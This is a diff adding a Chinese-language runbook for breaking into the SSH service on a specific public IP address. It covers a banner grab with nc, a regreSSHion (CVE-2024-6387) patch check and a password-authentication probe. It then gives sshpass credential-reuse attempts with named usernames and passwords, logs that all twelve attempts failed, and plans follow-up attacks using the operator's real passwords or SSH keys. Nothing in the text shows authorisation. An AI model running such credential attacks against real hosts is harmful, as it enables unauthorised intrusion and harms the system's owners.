@@ -1,0 +1,24 @@
+# 前置
+- 网络可达目标 22 端口（SSH 面不受 geo/CF 拦截，直连即可）。
+- 有 sshpass + OpenSSH 客户端。
+
+# 步骤
+1) 取 banner 判版本：
+   timeout 10 nc 216.250.97.6 22 </dev/null
+   → SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.18
+   版本在 regreSSHion (CVE-2024-6387) 窗口 8.5p1–9.7p1 内，但 Ubuntu 修订 3ubuntu0.18 已含 USN-6859-1 补丁（修复于 3ubuntu0.10），regreSSHion 不适用。
+2) 判认证方式：
+   ssh -o PreferredAuthentications=none -o ConnectTimeout=8 -o StrictHostKeyChecking=no root@216.250.97.6
+   → Permission denied (publickey,password) = password 认证开启。
+3) 定向凭据复用（每组恰一次，失败间隔 2s，禁字典爆破）：
+   sshpass -p '<PW>' ssh -v -o ConnectTimeout=8 -o StrictHostKeyChecking=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=1 <USER>@216.250.97.6 'id'
+   用户 × 密码：root/mp555/admin/bitop/booan × {As123123q1, As123123} 共 12 组。
+
+# 判据
+- 全部 12 组返回 "Permission denied (publickey,password)"，无 net-fail（通道稳定），grep 'uid=' 为空 → 零组成功，SSH 口令面收口。
+- 若返回 shell/uid= 则本收口失效。
+
+# 失败常见原因
+- 出口 IP 变化导致连接被防火墙干扰（net-fail ≠ auth-fail，注意区分）。
+- 后续若拿到运营者真实系统口令（如邮箱密码模式）复测某组命中，则收口对机密面失效。
+- 后续价值转向 SSH 密钥面 / 端口转发面。
